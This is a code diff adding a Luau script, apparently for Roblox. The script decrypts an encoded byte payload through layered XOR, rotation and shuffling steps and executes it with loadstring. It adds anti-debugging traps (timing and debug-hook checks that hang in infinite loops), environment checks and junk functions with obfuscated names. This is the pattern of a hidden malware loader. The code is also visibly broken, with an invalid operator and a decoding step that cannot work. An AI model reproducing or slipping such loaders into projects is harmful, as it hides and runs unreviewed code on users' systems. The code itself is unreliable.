@@ -1,0 +1,149 @@
+
+local function decrypt_payload()
+    local payload_table = ({
+    [1] = string.char(165),
+    [2] = string.char(252),
+    [3] = string.char(142),
+    [4] = string.char(111),
+    [5] = string.char(125),
+    [6] = string.char(253),
+    [7] = string.char(65),
+    [8] = string.char(115),
+    [9] = string.char(59),
+    [10] = string.char(161),
+    [11] = string.char(144),
+    [12] = string.char(160)
+})
+
+    -- Reconstruct bytes from table
+    local bytes = {}
+    for i = 1, #payload_table do
+        local char_func = payload_table[i]
+        local success, byte = pcall(loadstring("return " .. char_func))
+        if success then
+            bytes[i] = byte
+        else
+            error("Failed to reconstruct byte at position " .. i)
+        end
+    end
+
+    -- Reverse XOR chain
+    local key_chain = {0x5A, 0xA5, 0x3C, 0x7F, 0x12, 0xE9}
+    for j = #key_chain, 1, -1 do
+        local key = key_chain[j]
+        for i = 1, #bytes do
+            bytes[i] = bytes[i] ~ key ~ ((i-1) % 256)
+        end
+    end
+
+    -- Reverse bit rotation
+    for i = 1, #bytes do
+        local rotations = (i % 8) + 1
+        local val = bytes[i]
+
+        -- Rotate right by rotations
+        for r = 1, rotations do
+            val = ((val >>> 1) | (val << 7)) & 0xFF
+        end
+
+        bytes[i] = val
+    end
+
+    -- Reverse mathematical transformations
+    for i = 1, #bytes do
+        local val = bytes[i]
+        val = val ~ 0xAA
+        val = ((val - 13) * 183) % 256
+        if val < 0 then val = val + 256 end
+        bytes[i] = val
+    end
+
+    -- Reverse byte shuffling
+    local unshuffled = {}
+    for i = 1, #bytes do
+        local orig_pos = (i * 31 + #bytes * 7) % #bytes
+        unshuffled[orig_pos + 1] = bytes[i]
+    end
+
+    -- Convert back to string
+    local result = ""
+    for _, byte in ipairs(unshuffled) do
+        result = result .. string.char(byte)
+    end
+
+    return result
+end
+
+-- Validate and execute decrypted code
+local decrypted = decrypt_payload()
+
+-- Integrity check: ensure we got valid Lua code
+if not decrypted or #decrypted == 0 then
+    error("Decryption failed: empty payload")
+end
+
+-- Basic syntax check
+local success, func = pcall(loadstring, decrypted)
+if not success then
+    error("Decryption failed: invalid Lua syntax - " .. tostring(func))
+end
+
+if func then
+    local exec_success, exec_error = pcall(func)
+    if not exec_success then
+        error("Execution failed: " .. tostring(exec_error))
+    end
+else
+    error("Load failed: invalid function")
+end
+
+local OoCrtpqb=function()
+    local _0=os.clock()
+    for i=1,100000 do
+        local _1=math.sin(i)*math.cos(i)
+    end
+    local _2=os.clock()-_0
+    if _2>0.1 then
+        while true do end
+    end
+    if debug.gethook()then
+        while true do end
+    end
+    if not game or not workspace then
+        error("Invalid environment")
+    end
+end
+OoCrtpqb()
+
+local lYQSKOsY=function()
+    if not _VERSION or _VERSION~="Luau"then
+        error("Unsupported Lua version")
+    end
+    if not game.GetService then
+        error("Not in Roblox environment")
+    end
+    local _0={"Players","ReplicatedStorage","RunService"}
+    for _,_1 in ipairs(_0)do
+        if not pcall(function()game:GetService(_1)end)then
+            error("Missing required service: ".._1)
+        end
+    end
+end
+lYQSKOsY()
+
+local QImQKvck=function()
+    local _0={}
+    for i=1,math.random(10,50)do
+        _0[i]=string.char(math.random(32,126))
+    end
+    table.concat(_0)
+    local _1=os.time()
+    if _1>1000000000 then
+        _1=_1%1000000
+    end
+    local _2={}
+    for i=1,20 do
+        _2[i]=math.sin(i)+math.cos(i)
+    end
+end
+QImQKvck()
